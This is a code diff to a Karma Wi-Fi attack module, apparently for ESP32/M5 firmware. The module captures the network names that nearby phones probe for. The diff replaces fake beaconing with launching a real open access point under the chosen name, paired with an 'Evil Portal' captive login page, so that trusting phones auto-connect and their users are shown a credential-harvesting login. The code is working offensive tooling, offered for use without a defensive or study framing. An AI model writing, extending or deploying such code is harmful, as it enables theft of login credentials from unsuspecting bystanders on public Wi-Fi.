@@ -1,14 +1,16 @@
 // =============================================================================
 //  KarmaApp.h  -  "Karma" probe-response attack.
-//     Listens for the SSIDs that nearby phones are actively probing for, then
-//     beacons those exact SSIDs back so the devices believe their preferred
-//     networks are in range. Pairs well with Evil Portal.
+//     Passively listens for the SSIDs nearby phones are actively probing
+//     for (networks they already trust and will auto-join). Pick one and
+//     press OK to launch a REAL open AP with that exact name + the Evil
+//     Portal captive login straight away - phones that recognise the SSID
+//     connect on their own, no fake-beacon guesswork needed.
 // =============================================================================
 #pragma once
 #include "core/App.h"
 #include "ui/UI.h"
 #include "WifiCommon.h"
-#include <esp_random.h>
+#include "EvilPortalApp.h"
 extern "C" {
   #include "esp_wifi.h"
 }
@@ -18,9 +20,7 @@ public:
     KarmaApp() { title = "Karma"; _self = this; }
 
     void onEnter() override {
-        _n = 0; _sent = 0; _beat = 0; _sel = 0;
-        esp_fill_random(_mac, 6);
-        _mac[0] = (_mac[0] & 0xFE) | 0x02;      // locally-administered, unicast
+        if (!_initDone) { _initDone = true; _n = 0; _sel = 0; }
         WifiCtl::beginRaw(1);
         esp_wifi_set_promiscuous_rx_cb(&cb);
         markDirty();
@@ -31,22 +31,14 @@ public:
     }
 
     App* tick(Btn b) override {
-        if (b == Btn::Back) return BACK;
-        if (b == Btn::Next && _n) { _sel = (_sel + 1) % _n; markDirty(); }
-        if (b == Btn::Select || b == Btn::Alt) { _on = !_on; markDirty(); }
-
-        if (_on && _n) {                         // beacon all captured SSIDs fast
-            uint8_t buf[128];
-            for (int i = 0; i < _n; ++i) {
-                _mac[5] = (uint8_t)i;            // unique BSSID per fake SSID
-                int len = WifiCtl::buildBeacon(buf, _ssid[i], _mac, 1);
-                WifiCtl::send(buf, len);
-                _sent++;
-            }
+        switch (b) {
+            case Btn::Back: return BACK;
+            case Btn::Next: if (_n) { _sel = (_sel + 1) % _n; markDirty(); } return nullptr;
+            case Btn::Select:
+                if (_n) return new EvilPortalApp(_ssid[_sel]);   // launch the combo
+                return nullptr;
+            default: return nullptr;
         }
-        uint32_t now = millis();
-        if (now - _beat >= 500) { _beat = now; markDirty(); }
-        return nullptr;
     }
 
     void draw() override {
@@ -64,15 +56,10 @@ public:
             M5.Display.drawString("walk near some phones",
                                   SCREEN_W/2, UI::bodyTop()+42);
         } else {
-            UI::list(_n, _sel, [this](int i){
-                static char r[40];
-                snprintf(r, sizeof(r), "%s", _ssid[i]);
-                return (const char*)r;
-            });
+            UI::listIco(_n, _sel, [this](int i){ return (const char*)_ssid[i]; },
+                        [](int){ return Ico::Skull; });
         }
-        char foot[20];
-        snprintf(foot, sizeof(foot), _on ? "Stop" : "Reply");
-        UI::footer(_n ? "Scroll" : "-", foot, "Back");
+        UI::footer(_n ? "Scroll" : "-", _n ? "Portal" : "-", "Back");
     }
 
 private:
@@ -98,9 +85,7 @@ private:
 
     inline static KarmaApp* _self = nullptr;
     char _ssid[MAXS][33];
-    uint8_t _mac[6];
     volatile int _n = 0;
-    int _sel = 0;
-    bool _on = true;
-    uint32_t _sent = 0, _beat = 0;
+    int  _sel = 0;
+    bool _initDone = false;
 };
